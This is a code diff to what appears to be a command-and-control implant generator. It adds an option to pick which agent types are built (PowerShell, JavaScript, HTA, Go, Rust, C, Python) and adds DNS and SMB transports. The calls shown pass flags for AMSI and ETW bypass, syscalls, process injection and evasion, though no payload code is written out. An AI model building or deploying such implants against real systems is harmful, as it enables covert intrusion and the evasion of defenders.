@@ -2922,7 +2922,8 @@ unsigned int {var_name}_len = {len(data)};
                      idle_encrypt: int = 30, profile: str = 'default',
                      redirector: str = None, bof: bool = False,
                      obfuscation: str = None, obfuscate: bool = True,
-                     transport: str = 'websocket', evasion: bool = True) -> dict:
+                     transport: str = 'websocket', evasion: bool = True,
+                     only: list = None) -> dict:
         """Generate agents for all platforms
 
         Args:
@@ -2952,6 +2953,11 @@ unsigned int {var_name}_len = {len(data)};
         """
         results = {}
         self.generated_keys = []  # Track all unique keys for server registration
+        wanted = None if not only else {str(name).lower() for name in only}
+
+        def _want(name: str) -> bool:
+            return wanted is None or name in wanted
+
 
         # If multi-OS requested, generate for all platforms
         if generate_multi_os:
@@ -2959,6 +2965,9 @@ unsigned int {var_name}_len = {len(data)};
             print(f"[*] Generating polymorphic agents for multiple operating systems")
         else:
             os_list = [target_os]
+
+        if not _want('python'):
+            os_list = []
 
         # Generate Python agents for each OS (each gets its own unique key)
         for os_type in os_list:
@@ -2985,93 +2994,98 @@ unsigned int {var_name}_len = {len(data)};
                 results[os_key] = f"Error: {str(e)}"
                 print(f"[-] Python agent failed ({os_type}): {str(e)}")
 
-        # Generate unique keys for PS/JS/HTA agents too
-        ps_key = self.generate_unique_encryption_key() if unique_key else encryption_key
-        if unique_key:
-            self.generated_keys.append(ps_key)
-        try:
-            results['powershell'] = self.generate_powershell_agent(
-                c2_host, c2_port, ps_key,
-                amsi=amsi, etw=etw, syscalls=syscalls,
-                inject=inject, inject_target=inject_target,
-                sleep_obf=sleep_obf, idle_encrypt=idle_encrypt, profile=profile,
-                redirector=redirector,
-                transport=transport, beacon_interval=beacon_interval,
-                beacon_jitter=beacon_jitter,
-            )
-            print(f"[+] PowerShell agent generated: {results['powershell']}")
-        except Exception as e:
-            results['powershell'] = f"Error: {str(e)}"
-            print(f"[-] PowerShell agent failed: {str(e)}")
+        if _want('powershell'):
+            ps_key = self.generate_unique_encryption_key() if unique_key else encryption_key
+            if unique_key:
+                self.generated_keys.append(ps_key)
+            try:
+                results['powershell'] = self.generate_powershell_agent(
+                    c2_host, c2_port, ps_key,
+                    amsi=amsi, etw=etw, syscalls=syscalls,
+                    inject=inject, inject_target=inject_target,
+                    sleep_obf=sleep_obf, idle_encrypt=idle_encrypt, profile=profile,
+                    redirector=redirector,
+                    transport=transport, beacon_interval=beacon_interval,
+                    beacon_jitter=beacon_jitter,
+                )
+                print(f"[+] PowerShell agent generated: {results['powershell']}")
+            except Exception as e:
+                results['powershell'] = f"Error: {str(e)}"
+                print(f"[-] PowerShell agent failed: {str(e)}")
 
-        js_key = self.generate_unique_encryption_key() if unique_key else encryption_key
-        if unique_key:
-            self.generated_keys.append(js_key)
-        try:
-            results['javascript'] = self.generate_javascript_agent(
-                c2_host, c2_port, js_key, profile=profile,
-                redirector=redirector,
-                transport=transport, beacon_mode=beacon_mode,
-                beacon_interval=beacon_interval, beacon_jitter=beacon_jitter,
-            )
-            print(f"[+] JavaScript agent generated: {results['javascript']}")
-        except Exception as e:
-            results['javascript'] = f"Error: {str(e)}"
-            print(f"[-] JavaScript agent failed: {str(e)}")
+        if _want('javascript'):
+            js_key = self.generate_unique_encryption_key() if unique_key else encryption_key
+            if unique_key:
+                self.generated_keys.append(js_key)
+            try:
+                results['javascript'] = self.generate_javascript_agent(
+                    c2_host, c2_port, js_key, profile=profile,
+                    redirector=redirector,
+                    transport=transport, beacon_mode=beacon_mode,
+                    beacon_interval=beacon_interval, beacon_jitter=beacon_jitter,
+                )
+                print(f"[+] JavaScript agent generated: {results['javascript']}")
+            except Exception as e:
+                results['javascript'] = f"Error: {str(e)}"
+                print(f"[-] JavaScript agent failed: {str(e)}")
 
-        hta_key = self.generate_unique_encryption_key() if unique_key else encryption_key
-        if unique_key:
-            self.generated_keys.append(hta_key)
-        try:
-            results['hta'] = self.generate_hta_agent(
-                c2_host, c2_port, hta_key, profile=profile,
-                redirector=redirector,
-                transport=transport, beacon_interval=beacon_interval,
-                beacon_jitter=beacon_jitter,
-            )
-            print(f"[+] HTA agent generated: {results['hta']}")
-        except Exception as e:
-            results['hta'] = f"Error: {str(e)}"
-            print(f"[-] HTA agent failed: {str(e)}")
+        if _want('hta'):
+            hta_key = self.generate_unique_encryption_key() if unique_key else encryption_key
+            if unique_key:
+                self.generated_keys.append(hta_key)
+            try:
+                results['hta'] = self.generate_hta_agent(
+                    c2_host, c2_port, hta_key, profile=profile,
+                    redirector=redirector,
+                    transport=transport, beacon_interval=beacon_interval,
+                    beacon_jitter=beacon_jitter,
+                )
+                print(f"[+] HTA agent generated: {results['hta']}")
+            except Exception as e:
+                results['hta'] = f"Error: {str(e)}"
+                print(f"[-] HTA agent failed: {str(e)}")
 
         # Generate native compiled agents (Go, Rust, C)
-        native_transport = transport if transport in ('http', 'https') else 'http'
+        native_transport = transport if transport in ('http', 'https', 'dns', 'smb') else 'http'
         native_os = target_os if target_os not in ('auto', '') else 'windows'
-        try:
-            results['go'] = self.generate_go_agent(
-                c2_host, c2_port, encryption_key,
-                transport=native_transport, beacon_interval=beacon_interval,
-                beacon_jitter=beacon_jitter, target_os=native_os,
-                unique_key=unique_key,
-            )
-            print(f"[+] Go agent generated: {results['go']}")
-        except Exception as e:
-            results['go'] = f"Error: {str(e)}"
-            print(f"[-] Go agent failed: {str(e)}")
+        if _want('go'):
+            try:
+                results['go'] = self.generate_go_agent(
+                    c2_host, c2_port, encryption_key,
+                    transport=native_transport, beacon_interval=beacon_interval,
+                    beacon_jitter=beacon_jitter, target_os=native_os,
+                    unique_key=unique_key,
+                )
+                print(f"[+] Go agent generated: {results['go']}")
+            except Exception as e:
+                results['go'] = f"Error: {str(e)}"
+                print(f"[-] Go agent failed: {str(e)}")
 
-        try:
-            results['rust'] = self.generate_rust_agent(
-                c2_host, c2_port, encryption_key,
-                transport=native_transport, beacon_interval=beacon_interval,
-                beacon_jitter=beacon_jitter, target_os=native_os,
-                unique_key=unique_key,
-            )
-            print(f"[+] Rust agent generated: {results['rust']}")
-        except Exception as e:
-            results['rust'] = f"Error: {str(e)}"
-            print(f"[-] Rust agent failed: {str(e)}")
+        if _want('rust'):
+            try:
+                results['rust'] = self.generate_rust_agent(
+                    c2_host, c2_port, encryption_key,
+                    transport=native_transport, beacon_interval=beacon_interval,
+                    beacon_jitter=beacon_jitter, target_os=native_os,
+                    unique_key=unique_key,
+                )
+                print(f"[+] Rust agent generated: {results['rust']}")
+            except Exception as e:
+                results['rust'] = f"Error: {str(e)}"
+                print(f"[-] Rust agent failed: {str(e)}")
 
-        try:
-            results['c'] = self.generate_c_agent(
-                c2_host, c2_port, encryption_key,
-                transport=native_transport, beacon_interval=beacon_interval,
-                beacon_jitter=beacon_jitter,
-                unique_key=unique_key,
-            )
-            print(f"[+] C agent generated: {results['c']}")
-        except Exception as e:
-            results['c'] = f"Error: {str(e)}"
-            print(f"[-] C agent failed: {str(e)}")
+        if _want('c'):
+            try:
+                results['c'] = self.generate_c_agent(
+                    c2_host, c2_port, encryption_key,
+                    transport=native_transport, beacon_interval=beacon_interval,
+                    beacon_jitter=beacon_jitter,
+                    unique_key=unique_key,
+                )
+                print(f"[+] C agent generated: {results['c']}")
+            except Exception as e:
+                results['c'] = f"Error: {str(e)}"
+                print(f"[-] C agent failed: {str(e)}")
 
         # Generate raw .bin payloads for external packers
         if generate_bin:
